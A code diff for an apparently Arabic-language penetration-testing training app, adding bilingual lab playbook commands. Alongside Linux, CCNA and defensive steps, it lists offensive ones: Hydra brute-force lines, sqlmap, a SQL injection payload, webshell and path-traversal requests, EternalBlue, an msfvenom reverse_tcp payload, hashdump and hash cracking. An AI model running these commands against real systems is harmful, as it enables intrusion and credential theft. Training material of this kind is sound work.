@@ -1157,6 +1157,269 @@
     ]}
   ];
 
+
+  /* ---------- v2.9.0: missing commands added to every machine ----------
+     Rows: [section, titleAr, cmd, expectAr, titleEn, expectEn].
+     English pairs are exported so app.js can merge them into I18N_EN,
+     keeping each command next to its translation. Lab targets only. */
+  var EXTRA_I18N = {};
+  function registerExtra(titleAr, expectAr, titleEn, expectEn) {
+    if (titleAr && titleEn) EXTRA_I18N[titleAr] = titleEn;
+    if (expectAr && expectEn) EXTRA_I18N[expectAr] = expectEn;
+  }
+  function extraSteps(target, rows, beforeTitle) {
+    rows.forEach(function (r) {
+      var sec = target.filter(function (s) { return s.title === r[0]; })[0];
+      if (!sec) return;
+      registerExtra(r[1], r[3], r[4], r[5]);
+      var asArray = sec.steps.length && Array.isArray(sec.steps[0]);
+      var step = asArray ? [r[1], r[2], r[3]]
+        : { title: r[1], cmd: r[2], expect: r[3] };
+      var at = -1;
+      if (beforeTitle) {
+        for (var i = 0; i < sec.steps.length; i++) {
+          var t = Array.isArray(sec.steps[i]) ? sec.steps[i][0] : sec.steps[i].title;
+          if (t === beforeTitle) { at = i; break; }
+        }
+      }
+      if (at >= 0) sec.steps.splice(at, 0, step); else sec.steps.push(step);
+    });
+  }
+
+  /* Lab / Metasploitable playbooks */
+  PLAYBOOKS.splice(PLAYBOOKS.length - 1, 0, {
+    id: 'web-enum', title: 'تعداد الويب (Web Enumeration)',
+    match: function (s) { return [80, 443, 8080, 8180].indexOf(s.port) !== -1 || /^https?/i.test(s.service || ''); },
+    steps: []
+  });
+  registerExtra('تعداد الويب (Web Enumeration)', '', 'Web enumeration', '');
+  extraSteps(PLAYBOOKS, [
+    ['استطلاع وفحص (Recon)', 'فحص كل البورتات بسرعة', 'nmap -p- --min-rate 1000 {IP}', 'كل الـ65535 بورت، عشان ما يفوتكش بورت غريب', 'Fast full-port scan', 'All 65535 ports, so no odd port is missed'],
+    ['استطلاع وفحص (Recon)', 'فحص UDP لأهم البورتات', 'nmap -sU --top-ports 20 {IP}', 'خدمات UDP زي DNS وSNMP ما بتظهرش في فحص TCP', 'UDP scan of top ports', 'UDP services like DNS and SNMP do not show in a TCP scan'],
+    ['استطلاع وفحص (Recon)', 'سكربتات Nmap الافتراضية', 'nmap -sC -sV {IP}', 'معلومات زيادة عن الخدمات من سكربتات آمنة جاهزة', 'Default Nmap scripts', 'Extra service info from safe built-in scripts'],
+    ['تعداد الويب (Web Enumeration)', 'بصمة موقع الويب', 'whatweb http://{IP}', 'السيرفر والتقنيات اللي شغالة على الموقع', 'Fingerprint the website', 'The server and technologies running the site'],
+    ['تعداد الويب (Web Enumeration)', 'فحص ويب سريع بـNikto', 'nikto -h http://{IP}', 'ملفات وإعدادات خطيرة معروفة على سيرفر اللاب', 'Quick web scan with Nikto', 'Known dangerous files and settings on the lab server'],
+    ['تعداد الويب (Web Enumeration)', 'اكتشاف مجلدات مخفية', 'gobuster dir -u http://{IP} -w /usr/share/wordlists/dirb/common.txt', 'صفحات ومجلدات مش مربوطة في الموقع', 'Discover hidden directories', 'Pages and folders not linked from the site'],
+    ['تعداد الويب (Web Enumeration)', 'هيدرز الرد بس', 'curl -I http://{IP}', 'إصدار السيرفر والكوكيز وإعادة التوجيه من غير جسم الصفحة', 'Response headers only', 'Server version, cookies and redirects without the page body'],
+    ['Samba usermap_script (SMB)', 'تعداد SMB شامل', 'enum4linux -a {IP}', 'مشاركات ويوزرز ومعلومات نظام من SMB', 'Full SMB enumeration', 'Shares, users and system info from SMB'],
+    ['Samba usermap_script (SMB)', 'قائمة المشاركات من غير دخول', 'smbclient -L //{IP} -N', 'أسماء المشاركات المتاحة للضيف', 'List shares without login', 'Share names available to guests'],
+    ['Samba usermap_script (SMB)', 'سكربتات SMB في Nmap', 'nmap --script smb-os-discovery,smb-enum-shares -p 445 {IP}', 'نظام التشغيل والمشاركات من الفحص نفسه', 'SMB scripts in Nmap', 'Operating system and shares from the scan itself'],
+    ['Hydra على SSH (كلمات مرور ضعيفة)', 'طرق دخول SSH المتاحة', 'nmap --script ssh-auth-methods -p 22 {IP}', 'هل الدخول بالباسورد مفتوح أصلًا ولا مفاتيح بس', 'Available SSH login methods', 'Whether password login is even open or keys only'],
+    ['Hydra على SSH (كلمات مرور ضعيفة)', 'Hydra بهدوء على يوزر معروف', 'hydra -l root -P passwords.txt -t 4 ssh://{IP}', 'أربع محاولات متوازية بس عشان ما تقفلش الحساب بسرعة', 'Gentle Hydra on a known user', 'Only four parallel tries so the account locks less fast'],
+    ['Hydra على FTP', 'قائمة ملفات FTP كضيف', 'curl ftp://{IP}/ --user anonymous:anonymous', 'لو رجعت قائمة ملفات يبقى الدخول المجهول مفتوح', 'List FTP files as guest', 'A file list back means anonymous login is open'],
+    ['MySQL ببيانات ضعيفة', 'Hydra على MySQL', 'hydra -L users.txt -P passwords.txt mysql://{IP}', 'بيانات دخول صح لو ظهرت في النتيجة', 'Hydra against MySQL', 'Valid credentials if they appear in the result'],
+    ['MySQL ببيانات ضعيفة', 'عرض قواعد البيانات بعد الدخول', 'SHOW DATABASES;', 'اكتبه جوه MySQL بعد ما تدخل عشان تشوف القواعد', 'Show databases after login', 'Type it inside MySQL after logging in to see the databases'],
+    ['PostgreSQL ببيانات ضعيفة', 'قائمة قواعد PostgreSQL', 'psql -h {IP} -U postgres -l', 'هيطلب باسورد، ولو دخلت هتشوف القواعد كلها', 'List PostgreSQL databases', 'It asks for a password; inside you see every database'],
+    ['PostgreSQL ببيانات ضعيفة', 'Hydra على PostgreSQL', 'hydra -L users.txt -P passwords.txt postgres://{IP}', 'بيانات دخول صح لو ظهرت في النتيجة', 'Hydra against PostgreSQL', 'Valid credentials if they appear in the result'],
+    ['Tomcat Manager', 'هيدرز Tomcat', 'curl -I http://{IP}:8180/', 'تأكيد إن Tomcat هو اللي بيرد وإصداره من الهيدرز', 'Tomcat headers', 'Confirm Tomcat answers and read its version from headers'],
+    ['VNC بباسورد ضعيف', 'Hydra على VNC', 'hydra -P passwords.txt vnc://{IP}', 'VNC باسورد بس من غير يوزر، فملف باسوردات يكفي', 'Hydra against VNC', 'VNC uses a password only, so a password file is enough'],
+    ['VNC بباسورد ضعيف', 'فتح شاشة VNC', 'vncviewer {IP}', 'بعد ما تلاقي الباسورد هتشوف شاشة الجهاز', 'Open the VNC screen', 'After finding the password you see the machine screen'],
+    ['ما بعد الاختراق (Post-Exploitation)', 'صلاحيات sudo المتاحة', 'sudo -l', 'أوامر تقدر تشغلها كـroot، أول طريق لرفع الصلاحيات', 'Available sudo rights', 'Commands you can run as root, the first privilege-escalation path'],
+    ['ما بعد الاختراق (Post-Exploitation)', 'ملفات SUID', 'find / -perm -4000 -type f 2>/dev/null', 'برامج بتشتغل بصلاحية مالكها، وغلطاتها بترفعك لـroot', 'SUID files', 'Programs running as their owner; their flaws raise you to root'],
+    ['ما بعد الاختراق (Post-Exploitation)', 'المهام المجدولة', 'crontab -l; ls -la /etc/cron.d/', 'مهام بتشتغل لوحدها وممكن تستغلها أو تراقبها', 'Scheduled tasks', 'Tasks that run by themselves; you can abuse or watch them'],
+    ['ما بعد الاختراق (Post-Exploitation)', 'البورتات المستمعة على الهدف', 'ss -tulpn', 'خدمات داخلية مش باينة من بره الشبكة', 'Listening ports on the target', 'Internal services not visible from outside'],
+    ['ما بعد الاختراق (Post-Exploitation)', 'دمج passwd وshadow لـJohn', 'unshadow passwd.txt shadow.txt > combined.txt', 'اعمل الملفين بنفسك بـnano من اللي نسخته من الهدف، وبعدين اكسر combined.txt بـJohn', 'Merge passwd and shadow for John', 'Create both files yourself with nano from what you copied, then crack combined.txt with John'],
+    ['ما بعد الاختراق (Post-Exploitation)', 'كسر هاش لينكس بـHashcat', 'hashcat -m 1800 hash.txt passwords.txt', 'الوضع 1800 لهاشات sha512crypt بتاعة لينكس', 'Crack a Linux hash with Hashcat', 'Mode 1800 is for Linux sha512crypt hashes']
+  ]);
+
+  /* Linux machine */
+  extraSteps(LINUX_PLAYBOOKS, [
+    ['🧭 التنقل والملفات', 'تفاصيل ملف كاملة', 'stat file.txt', 'الحجم والصلاحيات ومواعيد التعديل والوصول', 'Full file details', 'Size, permissions and modify/access times'],
+    ['🧭 التنقل والملفات', 'المسار الكامل الحقيقي', 'realpath file.txt', 'بيحل الروابط والمسارات النسبية لعنوان مطلق', 'Real absolute path', 'Resolves links and relative paths to an absolute address'],
+    ['📄 عرض وتحرير النصوص', 'عرض الملف مقلوب', 'tac file.txt', 'آخر سطر الأول، مفيد مع اللوجز', 'Show a file reversed', 'Last line first, handy with logs'],
+    ['📄 عرض وتحرير النصوص', 'ترقيم الأسطر', 'nl file.txt', 'أرقام أسطر من غير ما تعدل الملف', 'Number the lines', 'Line numbers without editing the file'],
+    ['🔍 البحث', 'ملفات اتعدلت آخر أسبوع', 'find . -type f -mtime -7', 'إيه اللي اتغير قريب في المجلد ده', 'Files changed in the last week', 'What changed recently in this folder'],
+    ['🔍 البحث', 'بحث برقم السطر', 'grep -RIn "TODO" .', 'الكلمة ومكانها بالملف ورقم السطر', 'Search with line numbers', 'The word with its file and line number'],
+    ['🔐 الصلاحيات والملكية', 'صلاحية تنفيذ ليك ومنع الكتابة عن غيرك', 'chmod u+x,g-w file', 'تعديل صلاحيات بالحروف بدل الأرقام', 'Execute for you, no write for group', 'Edit permissions with letters instead of numbers'],
+    ['🔐 الصلاحيات والملكية', 'الصلاحيات الافتراضية للملفات الجديدة', 'umask', 'القناع اللي بيخصم من صلاحيات أي ملف جديد', 'Default permissions mask', 'The mask subtracted from every new file'],
+    ['👥 المستخدمين والمجموعات', 'آخر دخول لكل مستخدم', 'lastlog', 'حسابات ما دخلتش من زمان أو عمرها ما دخلت', 'Last login per user', 'Accounts idle for long or never used'],
+    ['👥 المستخدمين والمجموعات', 'انتهاء كلمة مرورك', 'chage -l $USER', 'مواعيد تغيير وانتهاء الباسورد بتاعك', 'Your password expiry', 'Your password change and expiry dates'],
+    ['⚙️ العمليات والخدمات', 'شجرة العمليات', 'pstree -p', 'مين شغّل مين، بأرقام العمليات', 'Process tree', 'Who started whom, with process IDs'],
+    ['⚙️ العمليات والخدمات', 'الخدمات اللي وقعت', 'systemctl --failed', 'خدمات فشلت تبدأ ومحتاجة تحقيق', 'Failed services', 'Services that failed to start and need a look'],
+    ['🌐 الشبكة', 'استعلام DNS مفصل', 'dig google.com', 'العنوان ووقت الرد وخادم DNS اللي جاوب', 'Detailed DNS lookup', 'Address, response time and answering DNS server'],
+    ['🌐 الشبكة', 'ملخص حالة الاتصالات', 'ss -s', 'أعداد الاتصالات بحالاتها في نظرة واحدة', 'Connection state summary', 'Connection counts by state at a glance'],
+    ['🌐 الشبكة', 'طلب ويب بتفاصيله', 'curl -v http://example.com', 'الاتصال والهيدرز رايح جاي قدام عينك', 'Verbose web request', 'Connection and headers both ways in front of you'],
+    ['📦 الحزم والتحديثات', 'ملفات حزمة مثبتة', 'dpkg -L nmap', 'كل ملف الحزمة حطته على الجهاز ومكانه', 'Files of an installed package', 'Every file the package placed and where'],
+    ['💾 الأقراص والمساحة', 'أكبر مجلدات البيت', 'du -sh ~/* 2>/dev/null | sort -h', 'مين واكل المساحة عندك بالترتيب', 'Biggest home folders', 'What eats your space, sorted'],
+    ['🗜️ الضغط والأرشفة', 'قائمة محتوى ZIP من غير فك', 'unzip -l archive.zip', 'شوف اللي جوه قبل ما تفك الضغط', 'List ZIP contents without extracting', 'See what is inside before extracting'],
+    ['✂️ فلترة النصوص', 'الاسم ورقم المستخدم من passwd', "awk -F: '{print $1, $3}' /etc/passwd", 'awk بيقسم بالفاصلة وبيطبع أعمدة مختارة', 'Name and UID from passwd', 'awk splits on colons and prints chosen columns'],
+    ['✂️ فلترة النصوص', 'أسطر من 1 ل10 بس', "sed -n '1,10p' file.txt", 'قص حتة من ملف طويل من غير ما تفتحه كله', 'Lines 1 to 10 only', 'Slice a long file without opening it all'],
+    ['✂️ فلترة النصوص', 'تنسيق JSON وقراءته', "jq '.' data.json", 'JSON مترتب وملون بدل سطر واحد طويل', 'Format and read JSON', 'Tidy colored JSON instead of one long line'],
+    ['🐚 الشل والمتغيرات', 'جلسة tmux جديدة', 'tmux new -s work', 'شغل يفضل عايش حتى لو قفلت التيرمينال', 'New tmux session', 'Work stays alive even if you close the terminal'],
+    ['🐚 الشل والمتغيرات', 'الرجوع لجلسة tmux', 'tmux attach -t work', 'ارجع لنفس الجلسة من أي تيرمينال', 'Reattach to tmux', 'Return to the same session from any terminal'],
+    ['🐚 الشل والمتغيرات', 'بحث في تاريخ الأوامر', 'Ctrl+R', 'اكتب حتة من أمر قديم وهيطلع لك، Enter لتنفيذه', 'Search command history', 'Type part of an old command and it appears; Enter runs it'],
+    ['🔑 SSH ونقل الملفات', 'نسخ مجلد كامل بـscp', 'scp -r folder user@host:/tmp/', 'نقل مجلد بكل اللي جواه لجهاز تاني', 'Copy a whole folder with scp', 'Move a folder with everything inside to another machine'],
+    ['🔑 SSH ونقل الملفات', 'مزامنة بتقدم واضح', 'rsync -avz --progress folder/ user@host:/backup/', 'بينقل اللي اتغير بس وبيوريك التقدم', 'Sync with visible progress', 'Copies only what changed and shows progress'],
+    ['🖥️ معلومات النظام', 'اسم الجهاز ونظامه', 'hostnamectl', 'الاسم والنظام والكيرنل والمعمارية في مكان واحد', 'Hostname and system info', 'Name, OS, kernel and architecture in one place'],
+    ['🛡️ فحص أمان سريع', 'ملفات يقدر أي حد يكتب فيها', 'find / -type f -perm -0002 2>/dev/null | head', 'ملفات مكشوفة للكتابة من الكل، علامة خطر', 'World-writable files', 'Files anyone can write to, a danger sign']
+  ]);
+
+  /* Famous attacks: verification/defense commands before the defense step */
+  extraSteps(FAMOUS_ATTACKS, [
+    ['📘 قبل ما تبدأ', 'عنوانك انت على الشبكة', 'ip a', 'اعرف عنوان جهازك قبل ما تفحص أي حاجة', 'Your own network address', 'Know your address before scanning anything'],
+    ['🪟 EternalBlue وWannaCry (2017)', 'تشغيل EternalBlue في اللاب', 'use exploit/windows/smb/ms17_010_eternalblue', 'وبعدين set RHOSTS {IP} وبعدين run، على ماشين ويندوز لاب بس', 'Run EternalBlue in the lab', 'Then set RHOSTS {IP} and run, on a Windows lab machine only'],
+    ['☕ Log4Shell (2021)', 'دور على Log4j على جهازك', 'find / -name "log4j*.jar" 2>/dev/null', 'تعرف لو المكتبة المصابة موجودة عندك أصلًا', 'Find Log4j on your machine', 'Know whether the vulnerable library exists on your system'],
+    ['💔 Heartbleed (2014)', 'إصدار OpenSSL عندك', 'openssl version', 'الإصدارات القديمة قبل 1.0.1g هي المصابة', 'Your OpenSSL version', 'Versions older than 1.0.1g are the vulnerable ones'],
+    ['🐚 Shellshock (2014)', 'إصدار Bash عندك', 'bash --version', 'قارنه بالإصدارات المصلحة بعد سبتمبر 2014', 'Your Bash version', 'Compare it with versions patched after September 2014'],
+    ['💉 SQL Injection — حقن قواعد البيانات', 'حمولة UNION للتجربة', "' UNION SELECT NULL,NULL-- -", 'على صفحة لاب مصابة بس، وعدد NULL بيتظبط حسب الأعمدة', 'UNION test payload', 'On a vulnerable lab page only; NULL count matches the columns'],
+    ['💉 SQL Injection — حقن قواعد البيانات', 'أتمتة بـsqlmap على اللاب', 'sqlmap -u "http://{IP}/page?id=1" --batch --dbs', 'على تطبيق لاب مصرح بيه بس، وبيعدد قواعد البيانات', 'Automate with sqlmap on the lab', 'On an authorized lab app only; it lists the databases'],
+    ['🔨 Brute Force — تخمين كلمات المرور', 'Hydra على نموذج دخول ويب', 'hydra -l admin -P passwords.txt {IP} http-post-form "/login:username=^USER^&password=^PASS^:Invalid"', 'على صفحة دخول لاب بس، وكلمة Invalid هي علامة الفشل', 'Hydra on a web login form', 'On a lab login page only; Invalid is the failure marker'],
+    ['🔓 كسر الهاشات بـJohn', 'كسر MD5 بـHashcat', 'hashcat -m 0 hash.txt passwords.txt', 'الوضع 0 لهاشات MD5، وأسرع بكتير على كارت شاشة', 'Crack MD5 with Hashcat', 'Mode 0 is MD5, and much faster on a GPU'],
+    ['🎭 MITM — الرجل في المنتصف', 'جدول ARP عندك', 'arp -a', 'عنوان MAC مكرر لجهازين علامة تسميم ARP', 'Your ARP table', 'One MAC for two devices signals ARP poisoning'],
+    ['🌊 SYN Flood — إغراق الخدمة', 'اتصالات نصف مفتوحة على سيرفرك', 'ss -tan state syn-recv | head', 'كتير منها يعني إغراق SYN شغال عليك', 'Half-open connections on your server', 'Many of them means a SYN flood is hitting you'],
+    ['🐄 Dirty COW — رفع الصلاحيات (2016)', 'إصدار الكيرنل بالتفصيل', 'uname -rv', 'الكيرنلات قبل أكتوبر 2016 هي المصابة', 'Detailed kernel version', 'Kernels before October 2016 are vulnerable'],
+    ['🕸️ Reverse Shell — الشل العكسي', 'تثبيت الشل العكسي', "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'", 'بيحول الشل البسيط لتيرمينال كامل بعد الاتصال', 'Stabilize the reverse shell', 'Turns a basic shell into a full terminal after connecting'],
+    ['📤 رفع Webshell', 'اختبار Webshell في اللاب', 'curl "http://{IP}/uploads/shell.php?cmd=id"', 'على سيرفر لاب رفعت عليه الملف بنفسك بس', 'Test a webshell in the lab', 'Only on a lab server where you uploaded the file yourself'],
+    ['🗂️ Directory Traversal وLFI', 'تجاوز بترميز مزدوج', 'curl "http://{IP}/page?file=....//....//etc/passwd"', 'على تطبيق لاب بس، لما الفلتر بيحذف ../ مرة واحدة', 'Double-encoding bypass', 'On a lab app only, when the filter strips ../ once'],
+    ['🏭 Stuxnet (2010)', 'بصمة أي ملف قبل تشغيله', 'sha256sum file.exe', 'قارن البصمة بالمصدر الرسمي قبل ما تثق في ملف', 'Fingerprint a file before running it', 'Compare the hash with the official source before trusting a file'],
+    ['☀️ SolarWinds (2020)', 'التحقق من توقيع تحديث', 'gpg --verify file.tar.gz.sig file.tar.gz', 'توقيع سليم يعني الملف جاي من صاحبه فعلًا', 'Verify an update signature', 'A good signature means the file really came from its owner'],
+    ['⛽ Colonial Pipeline (2021)', 'تحديثات مستنية عندك', 'sudo apt update && apt list --upgradable', 'أنظمة قديمة من غير تحديث هي أول باب للفدية', 'Pending updates on your system', 'Outdated unpatched systems are ransomware\'s first door'],
+    ['🎣 التصيد والهندسة الاجتماعية', 'سجلات حماية دومين', 'dig TXT example.com', 'سجلات SPF وDMARC بتقول مين يقدر يبعت باسم الدومين', 'Domain protection records', 'SPF and DMARC records say who may send as the domain']
+  ], 'الدفاع');
+
+  /* Defense */
+  extraSteps(DEFENSE_PLAYBOOKS, [
+    ['📘 عقلية المدافع', 'نسخة من إعدادات SSH قبل أي تعديل', 'cp -a /etc/ssh/sshd_config ~/sshd_config.bak', 'ترجع لها لو تعديلك قفل عليك الدخول', 'Back up SSH config before editing', 'Restore it if your edit locks you out'],
+    ['👀 علامات الاختراق', 'محاولات دخول فاشلة بالأسماء', 'sudo lastb -n 20', 'يوزرز غريبة بتتجرب على جهازك', 'Failed logins with usernames', 'Strange usernames being tried on your machine'],
+    ['👀 علامات الاختراق', 'مفاتيح SSH المزروعة', 'ls -la /home/*/.ssh/ 2>/dev/null', 'مفتاح ما حطيتوش انت يعني باب خلفي', 'Planted SSH keys', 'A key you did not add means a backdoor'],
+    ['🔌 البورتات والاتصالات', 'مين فاتح أي اتصال', 'sudo lsof -i -P -n | head -30', 'كل عملية واتصالها الشبكي باسمها', 'Who owns each connection', 'Every process with its network connection by name'],
+    ['🌐 كشف هجمات الويب', 'أخطاء سيرفر الويب', 'sudo tail -n 50 /var/log/apache2/error.log', 'محاولات فاشلة وأخطاء بتكشف الهجوم', 'Web server errors', 'Failed attempts and errors that reveal the attack'],
+    ['🌐 كشف هجمات الويب', 'بصمات أدوات الفحص في اللوجز', 'sudo grep -iE "sqlmap|nikto|nmap" /var/log/apache2/access.log | head', 'أدوات هجوم سايبة اسمها في الطلبات', 'Scanner fingerprints in logs', 'Attack tools leaving their names in requests'],
+    ['🔨 كشف التخمين وإيقافه', 'حالة fail2ban العامة', 'sudo fail2ban-client status', 'السجون الشغالة وعدد المحظورين في كل واحد', 'Overall fail2ban status', 'Active jails and banned counts in each'],
+    ['🧱 الجدار الناري', 'قواعد UFW مرقمة', 'sudo ufw status numbered', 'الترقيم بيخلي حذف قاعدة معينة سهل', 'Numbered UFW rules', 'Numbering makes deleting one rule easy'],
+    ['🧱 الجدار الناري', 'اقفل Telnet خالص', 'sudo ufw deny 23/tcp', 'بروتوكول من غير تشفير ما يستاهلش يفضل مفتوح', 'Block Telnet completely', 'An unencrypted protocol does not deserve to stay open'],
+    ['🩹 التحديثات والثغرات', 'حزم مستنية تحديث', 'apt list --upgradable', 'اعرف اللي ناقص قبل ما المهاجم يعرفه', 'Packages waiting for updates', 'Know what is missing before an attacker does'],
+    ['🦠 لو شكيت في اختراق', 'احفظ اللوجز قبل أي حاجة', 'sudo tar -czf ~/incident-logs.tar.gz /var/log/auth.log /var/log/syslog', 'الأدلة الأول، وبعدين التنضيف', 'Preserve logs before anything', 'Evidence first, cleanup after'],
+    ['💾 النسخ الاحتياطي ضد الفدية', 'اختبر نسختك الاحتياطية', 'tar -tzf backup.tar.gz | head', 'نسخة ما اتجربتش مش نسخة احتياطية', 'Test your backup', 'An untested backup is not a backup'],
+    ['💾 النسخ الاحتياطي ضد الفدية', 'بصمة النسخة الاحتياطية', 'sha256sum backup.tar.gz', 'تتأكد بعدين إن الملف ما اتلعبش فيه', 'Backup fingerprint', 'Later you can confirm the file was not tampered with'],
+    ['🎣 كشف التصيد', 'سجلات حماية دومين المرسل', 'dig TXT example.com', 'غياب SPF وDMARC علامة دومين سهل الانتحال', 'Sender domain protection records', 'Missing SPF and DMARC means an easy-to-spoof domain'],
+    ['📡 مراقبة الشبكة', 'مراقبة دخول SSH وRDP', "sudo tcpdump -i any -nn 'port 22 or port 3389' -c 20", 'مين بيحاول يدخل على خدمات الإدارة', 'Watch SSH and RDP traffic', 'Who is trying to reach management services'],
+    ['📡 مراقبة الشبكة', 'افحص شهادة TLS لموقعك', 'echo | openssl s_client -connect {IP}:443 -servername {IP} 2>/dev/null | openssl x509 -noout -dates -subject', 'تاريخ انتهاء الشهادة وصاحبها قبل ما تنتهي وتوقع الموقع', 'Check your site TLS certificate', 'Expiry date and owner before it expires and breaks the site'],
+    ['🏋️ تدريب عملي للمدافع', 'خط أساس للمستخدمين', 'cut -d: -f1 /etc/passwd > ~/baseline-users.txt', 'قارن بيه بعدين عشان تلقط أي حساب جديد', 'Baseline of users', 'Compare later to catch any new account']
+  ]);
+
+  /* CCNA */
+  extraSteps(CCNA_PLAYBOOKS, [
+    ['📘 نموذج OSI وTCP/IP', 'إصدار نظام الجهاز', 'show version', 'الموديل والنظام ووقت التشغيل من أول أمر', 'Device software version', 'Model, OS and uptime from the first command'],
+    ['🔢 عناوين IP وSubnetting', 'الشبكات المتصلة مباشرة', 'show ip route connected', 'الشبكات اللي الجهاز شايفها من غير راوتنج', 'Directly connected networks', 'Networks the device sees without routing'],
+    ['🔀 السويتشينج وVLAN', 'قائمة VLANs', 'show vlan brief', 'كل VLAN وبورتاتها في جدول واحد', 'VLAN list', 'Every VLAN and its ports in one table'],
+    ['🔀 السويتشينج وVLAN', 'حالة الترنك', 'show interfaces trunk', 'الترنكات وVLANs اللي معدية عليها', 'Trunk status', 'Trunks and the VLANs crossing them'],
+    ['🔀 السويتشينج وVLAN', 'حالة Spanning Tree', 'show spanning-tree', 'مين الجذر وأي بورتات مقفولة لمنع الحلقات', 'Spanning Tree status', 'Who is root and which ports block loops'],
+    ['🛣️ الراوتنج', 'جيران OSPF', 'show ip ospf neighbor', 'علاقة الجيرة قامت ولا واقفة في النص', 'OSPF neighbors', 'Whether adjacency formed or stuck halfway'],
+    ['🛣️ الراوتنج', 'بروتوكولات الراوتنج الشغالة', 'show ip protocols', 'إيه اللي شغال وإعداداته الأساسية', 'Running routing protocols', 'What is running and its basic settings'],
+    ['🌍 NAT وDHCP وDNS', 'ترجمات NAT الحالية', 'show ip nat translations', 'مين اتترجم لمين دلوقت على الراوتر', 'Current NAT translations', 'Who is translated to whom right now'],
+    ['🌍 NAT وDHCP وDNS', 'عناوين DHCP المتوزعة', 'show ip dhcp binding', 'كل جهاز وخد عنوان إيه من الخادم', 'DHCP leases handed out', 'Each device and the address it received'],
+    ['🧱 ACL وقوائم التحكم', 'كل قوائم التحكم', 'show access-lists', 'القوائم وقواعدها وعدادات المطابقة', 'All access lists', 'Lists, their rules and match counters'],
+    ['⌨️ أوامر سيسكو IOS', 'دخول وضع الإعدادات', 'configure terminal', 'من هنا تبدأ تعدل إعدادات الجهاز', 'Enter configuration mode', 'From here you edit device settings'],
+    ['⌨️ أوامر سيسكو IOS', 'حفظ الإعدادات بسرعة', 'write memory', 'اختصار حفظ الإعدادات الجارية في الذاكرة', 'Save settings quickly', 'Shortcut to save running config to memory'],
+    ['⌨️ أوامر سيسكو IOS', 'إلغاء حد الأسطر', 'terminal length 0', 'المخرجات الطويلة تطلع مرة واحدة من غير More', 'Disable line paging', 'Long output prints at once without More prompts'],
+    ['📶 الوايرلس', 'حالة واي فاي اللاب', 'netsh wlan show interfaces', 'الشبكة المتصلة وقوة الإشارة من ويندوز', 'Laptop Wi-Fi status', 'Connected network and signal from Windows'],
+    ['🩺 تشخيص الأعطال', 'حالة كل البورتات', 'show interfaces status', 'متصل ولا مقفول وسرعته في جدول واحد', 'All port statuses', 'Connected or down and speed in one table'],
+    ['🩺 تشخيص الأعطال', 'الأجهزة الجارة', 'show cdp neighbors', 'مين متوصل بيك مباشرة وبأي بورت', 'Neighbor devices', 'Who connects directly to you and on which port'],
+    ['🔐 أمان الشبكة الأساسي', 'تشفير كلمات المرور في الإعدادات', 'service password-encryption', 'الباسوردات ما تظهرش صريحة في ملف الإعدادات', 'Encrypt passwords in config', 'Passwords stop showing in plain text in the config'],
+    ['🔐 أمان الشبكة الأساسي', 'كلمة مرور Enable مشفرة', 'enable secret YourStrongPass', 'أقوى من enable password العادية بكتير', 'Encrypted enable password', 'Far stronger than a plain enable password']
+  ]);
+
+  /* Metasploit */
+  extraSteps(MSF_PLAYBOOKS, [
+    ['📘 الأساسيات', 'إصدار Metasploit', 'version', 'تتأكد إن نسختك حديثة قبل أي شغل', 'Metasploit version', 'Confirm your copy is current before working'],
+    ['🔍 البحث واختيار الموديول', 'بحث بالاسم والنوع', 'search name:smb type:auxiliary', 'فلترة أدق لما النتائج كتير', 'Search by name and type', 'Tighter filtering when results are many'],
+    ['⚙️ الإعدادات Options', 'إعدادات متقدمة', 'show advanced', 'خيارات مخفية زي التوقيتات والوكلاء', 'Advanced options', 'Hidden options like timeouts and proxies'],
+    ['⚙️ الإعدادات Options', 'حفظ إعداداتك', 'save', 'إعداداتك العامة تفضل موجودة بعد القفل', 'Save your settings', 'Global settings survive closing the console'],
+    ['📦 الـPayloads', 'قائمة المشفرات', 'show encoders', 'مشفرات تغيير شكل الـpayload المتاحة', 'Encoder list', 'Available payload encoders'],
+    ['📦 الـPayloads', 'توليد payload من الموديول', 'generate -f elf -o shell.elf', 'بيطلع ملف من إعدادات الموديول الحالي', 'Generate payload from module', 'Produces a file from current module settings'],
+    ['🛠️ msfvenom', 'صيغ الإخراج المتاحة', 'msfvenom --list formats', 'elf وexe وphp وغيرها حسب الهدف', 'Available output formats', 'elf, exe, php and more depending on target'],
+    ['🛠️ msfvenom', 'payload ويندوز للاب', 'msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.56.1 LPORT=4444 -f exe -o shell.exe', 'على ماشين ويندوز لاب بتاعتك بس', 'Windows payload for the lab', 'On your own Windows lab machine only'],
+    ['🎛️ الجلسات Sessions', 'تفاصيل الجلسات', 'sessions -v', 'الهدف واليوزر ونوع كل جلسة', 'Session details', 'Target, user and type of every session'],
+    ['🎛️ الجلسات Sessions', 'قفل كل الجلسات', 'sessions -K', 'تنضيف سريع بعد ما تخلص شغلك', 'Kill all sessions', 'Quick cleanup after finishing work'],
+    ['🐚 أوامر Meterpreter', 'أنا مين على الهدف', 'getuid', 'اليوزر اللي الجلسة شغالة بصلاحياته', 'Who am I on the target', 'The user your session runs as'],
+    ['🐚 أوامر Meterpreter', 'سحب هاشات الويندوز', 'hashdump', 'هاشات الحسابات من جهاز لاب ويندوز', 'Dump Windows hashes', 'Account hashes from a Windows lab machine'],
+    ['🐚 أوامر Meterpreter', 'بحث عن ملفات على الهدف', 'search -f *.txt', 'ملفات نصية في كل الجهاز من غير ما تلف بنفسك', 'Search files on the target', 'Text files across the machine without browsing manually'],
+    ['🧰 موديولات مساعدة Auxiliary', 'عناوين صفحات الويب', 'use auxiliary/scanner/http/title', 'عنوان كل موقع شغال على الهدف', 'Web page titles', 'Title of every site running on the target'],
+    ['🧰 موديولات مساعدة Auxiliary', 'مشاركات SMB', 'use auxiliary/scanner/smb/smb_enumshares', 'المشاركات وصلاحياتها على ماشين اللاب', 'SMB shares', 'Shares and their permissions on the lab machine'],
+    ['🎯 هجمات اللاب المشهورة', 'اكتشاف مجلدات الويب', 'use auxiliary/scanner/http/dir_scanner', 'مجلدات مخفية على سيرفر ويب اللاب', 'Discover web directories', 'Hidden folders on the lab web server'],
+    ['🗄️ قاعدة البيانات والمساحات', 'بيانات الدخول المتجمعة', 'creds', 'كل يوزر وباسورد اتجمعوا في الشغل', 'Collected credentials', 'Every username and password gathered'],
+    ['🗄️ قاعدة البيانات والمساحات', 'الثغرات المسجلة', 'vulns', 'الثغرات اللي الفحص سجلها على الأهداف', 'Recorded vulnerabilities', 'Vulnerabilities scans recorded on targets'],
